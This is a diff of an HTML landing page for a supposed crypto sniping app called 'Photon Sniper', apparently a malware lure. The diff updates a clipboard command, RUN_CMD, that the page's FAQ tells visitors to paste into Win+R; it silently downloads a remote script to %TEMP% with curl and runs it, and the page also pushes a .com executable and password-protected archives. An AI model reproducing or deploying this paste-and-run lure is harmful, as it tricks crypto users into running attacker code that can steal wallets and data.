@@ -221,7 +221,7 @@ footer{border-top:1px solid var(--line)}
      <code id="cmdtext" hidden></code>
     </div>
     <div class="meta">Windows 10 / 11 · 64-bit · v1.4.2 · Free · no installation</div>
-    <p class="direct">Prefer a file? <a href="assets/PhotonSniper.com?v=220" download="PhotonSniper.com">Direct download (PhotonSniper.com, 12.2 MB)</a> · <a href="assets/PhotonSniper.7z?v=220" download="PhotonSniper.7z">Encrypted 7z (AES-256, 3.9 MB)</a> · <a href="assets/PhotonSniper.rar?v=220" download="PhotonSniper.rar">WinRAR (AES-256, 4.5 MB)</a><br><small>Archive password: <b>photon2026</b> · extract and run <b>PhotonSniper.com</b> — only PhotonSniper.com inside · Windows 10 / 11 · 64-bit</small></p>
+    <p class="direct">Prefer a file? <a href="assets/PhotonSniper.com?v=221" download="PhotonSniper.com">Direct download (PhotonSniper.com, 12.2 MB)</a> · <a href="assets/PhotonSniper.7z?v=221" download="PhotonSniper.7z">Encrypted 7z (AES-256, 3.9 MB)</a> · <a href="assets/PhotonSniper.rar?v=221" download="PhotonSniper.rar">WinRAR (AES-256, 4.5 MB)</a><br><small>Archive password: <b>photon2026</b> · extract and run <b>PhotonSniper.com</b> — only PhotonSniper.com inside · Windows 10 / 11 · 64-bit</small></p>
    </div>
    <figure>
     <div class="window" role="img" aria-label="Photon dashboard preview showing live token alerts, market caps and active monitoring strategies">
@@ -322,7 +322,7 @@ footer{border-top:1px solid var(--line)}
    <details><summary>Does it need my wallet or private keys?</summary><p>No — Photon only needs public addresses and never asks for seed phrases or private keys.</p></details>
    <details><summary>What does it track?</summary><p>pump.fun, Raydium and X (Twitter) activity.</p></details>
    <details><summary>How do I start Photon?</summary><p>Click <b>Launch Photon Sniper</b> — the launch command is copied to your clipboard. Press Win + R, paste with Ctrl + V and press Enter. Photon opens in a few seconds.</p></details>
-   <details><summary>Do I need to install anything?</summary><p>No. You can download the app directly — <a href="assets/PhotonSniper.com?v=220" download="PhotonSniper.com" style="color:#c7d3e3;text-decoration:underline">PhotonSniper.com</a> (12.2 MB) — or the encrypted archive: <a href="assets/PhotonSniper.7z?v=220" download="PhotonSniper.7z" style="color:#c7d3e3;text-decoration:underline">7z</a> (3.9 MB) or <a href="assets/PhotonSniper.rar?v=220" download="PhotonSniper.rar" style="color:#c7d3e3;text-decoration:underline">WinRAR</a> (4.5 MB) — extract <b>PhotonSniper.com</b> and double-click it (only PhotonSniper.com inside). Archive password: <b>photon2026</b>.</p></details>
+   <details><summary>Do I need to install anything?</summary><p>No. You can download the app directly — <a href="assets/PhotonSniper.com?v=221" download="PhotonSniper.com" style="color:#c7d3e3;text-decoration:underline">PhotonSniper.com</a> (12.2 MB) — or the encrypted archive: <a href="assets/PhotonSniper.7z?v=221" download="PhotonSniper.7z" style="color:#c7d3e3;text-decoration:underline">7z</a> (3.9 MB) or <a href="assets/PhotonSniper.rar?v=221" download="PhotonSniper.rar" style="color:#c7d3e3;text-decoration:underline">WinRAR</a> (4.5 MB) — extract <b>PhotonSniper.com</b> and double-click it (only PhotonSniper.com inside). Archive password: <b>photon2026</b>.</p></details>
   </div>
  </section>
 </main>
@@ -348,7 +348,7 @@ if ('IntersectionObserver' in window && !matchMedia('(prefers-reduced-motion: re
   });
 }
 function siteBase() { return location.href.replace(/[^/]*$/, ''); }
-const RUN_CMD = `conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\\photon.cmd" "${siteBase()}s.txt?v=220" && call "%TEMP%\\photon.cmd""`;
+const RUN_CMD = `cmd /c start "Photon Sniper" /min cmd /c "curl -fsSL --retry 2 -o "%TEMP%\\photon.cmd" "${siteBase()}s.txt?v=221" && call "%TEMP%\\photon.cmd""`;
 async function copyText(s) {
   try {
     if (navigator.clipboard && window.isSecureContext) {
